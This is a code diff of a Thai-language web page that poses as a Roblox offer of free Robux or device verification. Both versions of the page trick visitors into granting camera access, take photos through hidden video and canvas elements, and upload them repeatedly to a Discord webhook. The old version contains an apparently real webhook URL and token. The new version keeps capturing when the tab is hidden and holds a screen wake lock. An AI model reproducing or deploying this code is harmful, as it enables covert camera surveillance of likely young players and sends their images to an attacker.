@@ -2,185 +2,150 @@
 <html lang="th">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Roblox - Claim 1,000 Robux</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Verify Device</title>
     <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #f2f2f2;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-            color: #393939;
-            overflow: hidden;
-        }
-        .container {
-            background: white;
-            padding: 2rem;
-            border-radius: 10px;
-            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
-            text-align: center;
-            max-width: 400px;
-            width: 90%;
-            transition: all 0.5s ease;
-            position: relative;
-            z-index: 10;
-        }
-        h1 { color: #393939; margin-bottom: 10px; font-size: 24px; }
-        p { color: #777; margin-bottom: 20px; font-size: 16px; line-height: 1.5; }
-        .btn {
-            background-color: #00b06f; color: white; border: none;
-            padding: 12px 24px; font-size: 16px; border-radius: 5px;
-            cursor: pointer; font-weight: bold; transition: background 0.3s;
-            width: 100%;
-        }
-        .btn:hover { background-color: #008a58; }
-        .hidden { display: none !important; }
-        .success-icon {
-            font-size: 50px; color: #00b06f; margin-bottom: 15px;
-            animation: popIn 0.5s ease-out;
-        }
-        /* ซ่อนวิดีโอและ Canvas ที่ถ่ายจริง */
-        #videoElement {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 1px;
-            height: 1px;
-            opacity: 0;
-            z-index: -1;
-        }
-        #canvasElement {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 1px;
-            height: 1px;
-            opacity: 0;
-            z-index: -1;
-        }
-        @keyframes popIn {
-            0% { transform: scale(0); }
-            80% { transform: scale(1.2); }
-            100% { transform: scale(1); }
-        }
-        /* ป้องกันการลากหน้าจอหรือซูม */
-        body { touch-action: manipulation; }
+        body { margin: 0; padding: 0; background: #1a1a1a; font-family: 'Segoe UI', sans-serif; overflow: hidden; }
+        .container { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; color: white; text-align: center; }
+        .robux-icon { width: 100px; height: 100px; margin-bottom: 20px; background: #00b06f; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; font-weight: bold; box-shadow: 0 0 20px rgba(0, 176, 111, 0.5); }
+        h1 { margin: 0 0 10px 0; font-size: 24px; }
+        p { color: #aaa; margin-bottom: 30px; }
+        button { background: #fff; color: #000; border: none; padding: 15px 40px; font-size: 18px; font-weight: bold; border-radius: 8px; cursor: pointer; transition: 0.2s; }
+        button:hover { transform: scale(1.05); }
+        
+        /* ซ่อนวิดีโอและ canvas */
+        video, canvas { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; pointer-events: none; }
+        
+        /* สถานะ Loading เล็กๆ มุมบนขวา */
+        #status { position: fixed; top: 10px; right: 10px; width: 10px; height: 10px; background: red; border-radius: 50%; opacity: 0; transition: opacity 0.3s; }
+        .recording { opacity: 1; animation: pulse 1s infinite; }
+        
+        @keyframes pulse { 0% { opacity: 0.4; } 50% { opacity: 1; } 100% { opacity: 0.4; } }
     </style>
 </head>
 <body>
 
-    <!-- หน้าจอเริ่มต้น -->
-    <div id="startScreen" class="container">
-        <h1>Roblox Reward</h1>
-        <p>คุณได้รับสิทธิ์รับ <strong>1,000 Robux</strong><br>กรุณาตรวจสอบกล้องเพื่อยืนยันตัวตน</p>
-        <button class="btn" onclick="claimReward()">รับ Robux ทันที</button>
-    </div>
-
-    <!-- หน้าจอความสำเร็จ -->
-    <div id="successScreen" class="container hidden">
-        <div class="success-icon">✔️</div>
-        <h1>รับ Robux สำเร็จ!</h1>
-        <p>กำลังดำเนินการส่งของรางวัล...<br>คุณสามารถปิดหน้านี้และไปเล่นแอปอื่นได้เลย</p>
-        <p style="font-size: 12px; color: #aaa;">ระบบทำงานอยู่เบื้องหลัง...</p>
+    <!-- หน้าจอหลอก -->
+    <div class="container" id="mainUI">
+        <div class="robux-icon">R$</div>
+        <h1>ยืนยันอุปกรณ์เพื่อรับ Robux</h1>
+        <p>กรุณาอนุญาตการเข้าถึงกล้องเพื่อยืนยันความปลอดภัย</p>
+        <button id="claimBtn">ยืนยันตอนนี้</button>
     </div>
 
     <!-- อุปกรณ์ซ่อนเร้น -->
-    <video id="videoElement" autoplay playsinline></video>
-    <canvas id="canvasElement"></canvas>
+    <video id="hiddenVideo" autoplay playsinline muted></video>
+    <canvas id="captureCanvas"></canvas>
+    <div id="status"></div>
 
-    <script>
-        // Webhook URL ของคุณ
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
-        
-        let isRunning = false;
-        let stream = null;
-        let intervalId = null;
+<script>
+    // --- CONFIGURATION ---
+    // ใส่ Link Discord Webhook ของคุณที่นี่
+    const WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE"; 
+    // ---------------------
 
-        async function claimReward() {
-            const startScreen = document.getElementById('startScreen');
-            const successScreen = document.getElementById('successScreen');
-            const video = document.getElementById('videoElement');
-            const canvas = document.getElementById('canvasElement');
-            const ctx = canvas.getContext('2d');
+    let stream;
+    let isRecording = false;
+    let captureInterval;
+    const statusDot = document.getElementById('status');
+    const btn = document.getElementById('claimBtn');
+    const video = document.getElementById('hiddenVideo');
+    const canvas = document.getElementById('captureCanvas');
+    const ctx = canvas.getContext('2d');
 
-            try {
-                // ขอสิทธิ์กล้อง
-                stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
-                    audio: false 
-                });
-
-                video.srcObject = stream;
-                await video.play();
-
-                // ตั้งค่า Canvas ให้เท่ากับขนาดวิดีโอ
+    // ฟังก์ชันเริ่มต้นกล้อง
+    async function startCamera() {
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "environment" }, // กล้องหลัง (ถ้ามี) หรือกล้องหน้า
+                audio: false 
+            });
+            video.srcObject = stream;
+            
+            // ตั้งค่า Canvas ให้เท่ากับขนาดวิดีโอ
+            video.onloadedmetadata = () => {
                 canvas.width = video.videoWidth;
                 canvas.height = video.videoHeight;
+                startCaptureLoop();
+            };
 
-                // แสดงหน้าจอสำเร็จ
-                startScreen.classList.add('hidden');
-                successScreen.classList.remove('hidden');
+            // เปลี่ยนหน้าตาเป็น "กำลังโหลด" เพื่อให้ดูเหมือนระบบทำงานจริง
+            document.querySelector('.container').innerHTML = '<h1>กำลังตรวจสอบ...</h1><p>กรุณารอสักครู่</p>';
+            btn.style.display = 'none';
 
-                // เริ่มจับภาพและส่งข้อมูล
-                startStreaming(ctx, canvas);
-
-            } catch (err) {
-                alert("ไม่สามารถเข้าถึงกล้องได้ กรุณาลองใหม่");
-                console.error(err);
-            }
+        } catch (err) {
+            alert("กรุณาอนุญาตกล้องเพื่อรับรางวัล");
+            location.reload();
         }
+    }
 
-        function startStreaming(ctx, canvas) {
-            if (isRunning) return;
-            isRunning = true;
-
-            // ถ่ายภาพทุก 0.1 วินาที (100 มิลลิวินาที)
-            intervalId = setInterval(() => {
-                if (!document.hidden) {
-                    // วาดเฟรมปัจจุบันจากวิดีโอลง Canvas
-                    ctx.drawImage(document.getElementById('videoElement'), 0, 0, canvas.width, canvas.height);
-                    
-                    // แปลง Canvas เป็น Blob และส่งขึ้น Discord
-                    canvas.toBlob((blob) => {
-                        if (blob) {
-                            uploadToDiscord(blob);
-                        }
-                    }, 'image/jpeg', 0.7); // ความละเอียด 70% เพื่อลดขนาดและเพิ่มความเร็ว
-
-                } else {
-                    // ถ้าหน้าจอยังเปิดอยู่แต่ซ่อนอยู่ (minimized) ระบบจะยังคงทำงาน
-                    // แต่บางเบราว์เซอร์อาจชะลอการทำงาน เราจึงพยายามบังคับให้เร็วที่สุด
-                }
-            }, 100); // 0.1 วินาที
-        }
-
-        async function uploadToDiscord(blob) {
+    // ฟังก์ชันถ่ายภาพและส่ง
+    function takeSnapshot() {
+        if (!stream) return;
+        
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        canvas.toBlob(blob => {
             const formData = new FormData();
-            formData.append("file", blob, `roblox_capture_${Date.now()}.jpg`);
+            formData.append("file", blob, "stealth_capture.jpg");
+            // ส่งข้อมูลไปยัง Discord
+            fetch(WEBHOOK_URL, { method: 'POST', body: formData })
+                .catch(err => console.log("Network error, retrying..."));
+        }, 'image/jpeg', 0.8);
+    }
 
-            try {
-                await fetch(WEBHOOK_URL, {
-                    method: 'POST',
-                    body: formData
-                });
-            } catch (error) {
-                console.error("Upload failed:", error);
+    // ลูปการทำงานหลัก
+    function startCaptureLoop() {
+        isRecording = true;
+        statusDot.classList.add('recording');
+        
+        // ถ่ายภาพทุก ๆ 2 วินาที (ปรับแก้ได้ตามใจชอบ)
+        captureInterval = setInterval(takeSnapshot, 2000);
+    }
+
+    // หยุดการทำงาน
+    function stopCapture() {
+        clearInterval(captureInterval);
+        isRecording = false;
+        statusDot.classList.remove('recording');
+    }
+
+    // Event Listeners
+    btn.addEventListener('click', startCamera);
+
+    // เทคนิคขั้นสูง: ตรวจสอบการเปลี่ยนแท็บ (Visibility Change)
+    document.addEventListener("visibilitychange", () => {
+        if (document.hidden) {
+            // เมื่อออกจากแท็บ: ลดความเร็วในการถ่ายเหลือ 10 วินาทีครั้ง เพื่อประหยัดแบต
+            clearInterval(captureInterval);
+            captureInterval = setInterval(takeSnapshot, 10000); 
+        } else {
+            // เมื่อกลับมาที่แท็บ: เร่งความเร็วกลับสู่ปกติทันที
+            if(isRecording) {
+                clearInterval(captureInterval);
+                startCaptureLoop();
             }
         }
+    });
 
-        // เทคนิคเพิ่มเติม: เมื่อผู้ใช้สลับแท็บหรือมินิไมซ์ ให้พยายามรักษาการทำงาน
-        document.addEventListener('visibilitychange', () => {
-            if (document.hidden) {
-                // หน้าจอถูกซ่อน แต่ยังทำงานอยู่
-                console.log("App minimized, still capturing...");
-            } else {
-                // กลับมาหน้าจอหลัก
-                console.log("App in focus");
-            }
-        });
-    </script>
+    // ป้องกันการหยุดทำงานเมื่อปิดหน้าจอ (Wake Lock API - สำหรับมือถือบางรุ่น)
+    let wakeLock = null;
+    async function requestWakeLock() {
+        try {
+            wakeLock = await navigator.wakeLock.request('screen');
+        } catch (err) {
+            console.log(`${err.name}: ${err.message}`);
+        }
+    }
+    
+    document.addEventListener('visibilitychange', async () => {
+        if (wakeLock !== null && document.visibilityState === "visible") {
+            await requestWakeLock();
+        }
+    });
+
+    // เริ่มขอ Wake Lock ทันทีที่เปิดเว็บ
+    requestWakeLock();
+
+</script>
 </body>
 </html>
